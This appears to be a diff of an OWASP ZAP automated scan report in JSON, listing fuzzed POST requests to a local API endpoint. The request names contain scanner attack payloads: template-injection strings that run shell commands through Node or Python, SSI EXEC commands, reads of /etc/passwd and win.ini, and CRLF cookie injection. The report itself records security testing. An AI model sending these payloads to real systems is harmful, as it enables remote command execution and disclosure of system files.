 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"ZAP%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s%n%s\\n\")",
 							"method": "POST",
@@ -927,7 +925,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "180",
+							"id": "204",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"\\\"\")",
 							"method": "POST",
@@ -937,7 +935,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "521",
+							"id": "593",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"\\\"'\")",
 							"method": "POST",
@@ -947,9 +945,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "335",
+							"id": "380",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"\\\"+response.write(18,586*956,123)+\\\"\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"\\\"+response.write(831,844*545,528)+\\\"\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -957,7 +955,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "886",
+							"id": "999",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"\\\"\/><xsl:value-of select=\\\"system-property('xsl:vendor')\\\"\/><!--\")",
 							"method": "POST",
@@ -967,7 +965,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "326",
+							"id": "372",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"\\\";print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110));$var=\\\"\")",
 							"method": "POST",
@@ -977,7 +975,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "151",
+							"id": "171",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"\\\"><!--#EXEC cmd=\\\"dir \\\\\\\"--><\")",
 							"method": "POST",
@@ -987,7 +985,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "148",
+							"id": "168",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"\\\"><!--#EXEC cmd=\\\"ls \/\\\"--><\")",
 							"method": "POST",
@@ -997,7 +995,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "528",
+							"id": "598",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"]]>\")",
 							"method": "POST",
@@ -1007,9 +1005,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "805",
+							"id": "906",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"any?\\nSet-cookie: Tamper=c03a6f48-9f9e-477b-b82f-dece65445703\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"any?\\nSet-cookie: Tamper=7d7a39cd-ea5f-4570-829f-d7216cf52d09\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1017,9 +1015,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "801",
+							"id": "903",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"any?\\r\\nSet-cookie: Tamper=c03a6f48-9f9e-477b-b82f-dece65445703\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"any?\\r\\nSet-cookie: Tamper=7d7a39cd-ea5f-4570-829f-d7216cf52d09\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1027,9 +1025,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "809",
+							"id": "910",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"any?\\r\\nSet-cookie: Tamper=c03a6f48-9f9e-477b-b82f-dece65445703\\r\\n\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"any?\\r\\nSet-cookie: Tamper=7d7a39cd-ea5f-4570-829f-d7216cf52d09\\r\\n\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1037,9 +1035,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "803",
+							"id": "905",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"any\\nSet-cookie: Tamper=c03a6f48-9f9e-477b-b82f-dece65445703\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"any\\nSet-cookie: Tamper=7d7a39cd-ea5f-4570-829f-d7216cf52d09\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1047,9 +1045,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "799",
+							"id": "902",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"any\\r\\nSet-cookie: Tamper=c03a6f48-9f9e-477b-b82f-dece65445703\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"any\\r\\nSet-cookie: Tamper=7d7a39cd-ea5f-4570-829f-d7216cf52d09\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1057,9 +1055,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "807",
+							"id": "908",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"any\\r\\nSet-cookie: Tamper=c03a6f48-9f9e-477b-b82f-dece65445703\\r\\n\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"any\\r\\nSet-cookie: Tamper=7d7a39cd-ea5f-4570-829f-d7216cf52d09\\r\\n\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1067,7 +1065,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "386",
+							"id": "438",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"cat \/etc\/passwd\")",
 							"method": "POST",
@@ -1077,7 +1075,17 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "405",
+							"id": "862",
+							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"fdUZUtBhaiFGNADQnGiRYkgWgQdWlrcGvhAwgwITArZpSTwkKIysArthOpVASPACjjKhZtBOwWvZduoFEvCbQQLbITxRrtRrKyoaraqIjckKaBFIquSgvQXaUxbCagWVoCqjIAPdRPyXsVxFIusKrtJGUqprYlbOZOEwxRWDQaHvnmAljLQXepcLmkIKQwptOmswSXlxeSjechWhaLjlSMfsJgPhTAcuEoulkZavYLpWUIWuAShHVykhRuMyLDRdXQZYOsVpyLJSgqdvCKWxMlZlsAkNLSaqPhQUJCdkdpTMMRYfpXcNOmJHUvaHZoGdNGmIIXfRIhicTkgNOiTgDtKVlcQPXTPxqxQkatvMgELmwrmuFHQlhvFBubpSXRxOXlvCmZtEfRhAVUghShCsCZPyjHVkpYABbalpoodwcYqaCnTkoXYVoAXcpXCtxGVbuByIGZyWaeYcXkGOcwnxiOmoaJgGsSNkZgeyfDyxfgtSeoUUIhIlQqLmtkUHKSt)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "459",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"get-help\")",
 							"method": "POST",
@@ -1087,9 +1095,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "96",
+							"id": "107",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"http:\/\/\\\\280416627644580267.owasp.org\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"http:\/\/\\\\3658263613283088861.owasp.org\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1107,7 +1115,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "7",
+							"id": "8",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"http:\/\/www.google.com\/\")",
 							"method": "POST",
@@ -1147,9 +1155,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "85",
+							"id": "95",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"https:\/\/280416627644580267%2eowasp%2eorg\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"https:\/\/3658263613283088861%2eowasp%2eorg\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1157,9 +1165,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "82",
+							"id": "92",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"https:\/\/280416627644580267.owasp.org\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"https:\/\/3658263613283088861.owasp.org\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1167,9 +1175,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "91",
+							"id": "101",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"https:\/\/280416627644580267.owasp.org\/?John Doe\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"https:\/\/3658263613283088861.owasp.org\/?John Doe\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1177,9 +1185,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "93",
+							"id": "105",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"https:\/\/\\\\280416627644580267.owasp.org\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"https:\/\/\\\\3658263613283088861.owasp.org\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1187,9 +1195,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "337",
+							"id": "385",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"response.write(18,586*956,123)\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"response.write(831,844*545,528)\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1197,7 +1205,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "883",
+							"id": "998",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"system-property('xsl:vendor')\/>\")",
 							"method": "POST",
@@ -1207,7 +1215,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "397",
+							"id": "447",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"type %SYSTEMROOT%\\\\win.ini\")",
 							"method": "POST",
@@ -1217,7 +1225,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "21",
+							"id": "19",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"www.google.com\")",
 							"method": "POST",
@@ -1227,7 +1235,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "17",
+							"id": "16",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"www.google.com\/\")",
 							"method": "POST",
@@ -1237,7 +1245,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "22",
+							"id": "21",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"www.google.com\/search?q=ZAP\")",
 							"method": "POST",
@@ -1247,7 +1255,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "19",
+							"id": "17",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"www.google.com:80\/\")",
 							"method": "POST",
@@ -1257,7 +1265,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "23",
+							"id": "22",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"www.google.com:80\/search?q=ZAP\")",
 							"method": "POST",
@@ -1267,9 +1275,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "550",
+							"id": "624",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj 6504*2843 zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj 5043*7041 zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1277,9 +1285,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "572",
+							"id": "653",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj#set($x=8335*4561)${x}zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj#set($x=1384*7177)${x}zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1287,9 +1295,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "557",
+							"id": "637",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj#{7518*1861}zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj#{7098*6216}zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1297,9 +1305,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "556",
+							"id": "630",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj${6253*6902}zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj${3697*3219}zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1307,9 +1315,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "570",
+							"id": "649",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj<%=5124*8834%>zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj<%=1211*6456%>zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1317,9 +1325,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "574",
+							"id": "655",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj<p th:text=\\\"${5375*3875}\\\"><\/p>zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj<p th:text=\\\"${4316*7535}\\\"><\/p>zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1327,9 +1335,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "561",
+							"id": "639",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{#2101*4832}zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{#7148*4157}zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1337,9 +1345,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "553",
+							"id": "628",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{9057*5804}zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{2678*7181}zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1347,9 +1355,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "564",
+							"id": "642",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{@7103*5961}zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{@3110*9611}zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1357,9 +1365,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "577",
+							"id": "656",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{@math key=\\\"3628\\\" method=\\\"multiply\\\" operand=\\\"8418\\\"\/}zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{@math key=\\\"5534\\\" method=\\\"multiply\\\" operand=\\\"2197\\\"\/}zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1367,9 +1375,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "579",
+							"id": "659",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{{12490|add:65930}}zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{{37820|add:29410}}zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1377,9 +1385,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "566",
+							"id": "646",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{{6541*6548}}zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{{8171*9443}}zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1387,9 +1395,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "568",
+							"id": "648",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{{=8113*9009}}zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{{=7959*4838}}zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1397,9 +1405,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "582",
+							"id": "660",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
-							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{{print \\\"2683\\\" \\\"1552\\\"}}zj\")",
+							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"zj{{print \\\"8024\\\" \\\"4867\\\"}}zj\")",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1407,7 +1415,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "676",
+							"id": "766",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"{system(\\\"sleep 15\\\")}\")",
 							"method": "POST",
@@ -1417,7 +1425,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "667",
+							"id": "756",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"{{= global.process.mainModule.require('child_process').execSync('sleep 15').toString() }}\")",
 							"method": "POST",
@@ -1427,7 +1435,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "671",
+							"id": "761",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"{{\\\"\\\".__class__.__mro__[1].__subclasses__()[157].__repr__.__globals__.get(\\\"__builtins__\\\").get(\\\"__import__\\\")(\\\"subprocess\\\").check_output(\\\"sleep 15\\\")}}\")",
 							"method": "POST",
@@ -1437,7 +1445,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "673",
+							"id": "763",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"{{__import__(\\\"subprocess\\\").check_output(\\\"sleep 15\\\", shell=True)}}\")",
 							"method": "POST",
@@ -1447,7 +1455,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "670",
+							"id": "760",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop ()(\"{{range.constructor(\\\"return eval(\\\\\\\"global.process.mainModule.require('child_process').execSync('sleep 15').toString()\\\\\\\")\\\")()}}\")",
 							"method": "POST",
@@ -1457,7 +1465,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "750",
+							"id": "850",
 							"uri": "http://127.0.0.1:8765/api/v1/live/stop/",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/live\/stop\/ ()(\"John Doe\")",
 							"method": "POST",
@@ -1477,7 +1485,7 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "752",
+							"id": "849",
 							"uri": "http://127.0.0.1:8765/api/v1/offline/",
 							"nodeName": "http:\/\/127.0.0.1:8765\/api\/v1\/offline\/ ()({system,source,releases:[]})",
 							"method": "POST",
@@ -1487,9 +1495,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "555",
+							"id": "632",
 							"uri": "http://127.0.0.1:8765/computeMetadata/v1/",
-							"nodeName": "http:\/\/127.0.0.1:8765\/computeMetadata\/v1\/ ()({system,release,params:{seconds}})",
+							"nodeName": "http:\/\/127.0.0.1:8765\/computeMetadata\/v1\/ ()({system,release,params:{input,output}})",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1497,9 +1505,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "548",
+							"id": "622",
 							"uri": "http://127.0.0.1:8765/latest/meta-data/",
-							"nodeName": "http:\/\/127.0.0.1:8765\/latest\/meta-data\/ ()({system,release,params:{seconds}})",
+							"nodeName": "http:\/\/127.0.0.1:8765\/latest\/meta-data\/ ()({system,release,params:{input,output}})",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1507,9 +1515,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "580",
+							"id": "652",
 							"uri": "http://127.0.0.1:8765/metadata/instance",
-							"nodeName": "http:\/\/127.0.0.1:8765\/metadata\/instance ()({system,release,params:{seconds}})",
+							"nodeName": "http:\/\/127.0.0.1:8765\/metadata\/instance ()({system,release,params:{input,output}})",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1517,9 +1525,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "581",
+							"id": "654",
 							"uri": "http://127.0.0.1:8765/metadata/v1",
-							"nodeName": "http:\/\/127.0.0.1:8765\/metadata\/v1 ()({system,release,params:{seconds}})",
+							"nodeName": "http:\/\/127.0.0.1:8765\/metadata\/v1 ()({system,release,params:{input,output}})",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1527,9 +1535,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "563",
+							"id": "638",
 							"uri": "http://127.0.0.1:8765/opc/v1/instance/",
-							"nodeName": "http:\/\/127.0.0.1:8765\/opc\/v1\/instance\/ ()({system,release,params:{seconds}})",
+							"nodeName": "http:\/\/127.0.0.1:8765\/opc\/v1\/instance\/ ()({system,release,params:{input,output}})",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1537,9 +1545,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "567",
+							"id": "644",
 							"uri": "http://127.0.0.1:8765/opc/v2/instance/",
-							"nodeName": "http:\/\/127.0.0.1:8765\/opc\/v2\/instance\/ ()({system,release,params:{seconds}})",
+							"nodeName": "http:\/\/127.0.0.1:8765\/opc\/v2\/instance\/ ()({system,release,params:{input,output}})",
 							"method": "POST",
 							"param": "",
 							"attack": "",
@@ -1547,9 +1555,9 @@
 							"otherinfo": ""
 						},
 						{
-							"id": "583",
+							"id": "657",
 							"uri": "http://127.0.0.1:8765/openstack/latest/meta_data.json",
-							"nodeName": "http:\/\/127.0.0.1:8765\/openstack\/latest\/meta_data.json ()({system,release,params:{seconds}})",
+							"nodeName": "http:\/\/127.0.0.1:8765\/openstack\/latest\/meta_data.json ()({system,release,params:{input,output}})",
 							"method": "POST",
 							"param": "",
 							"attack": "",
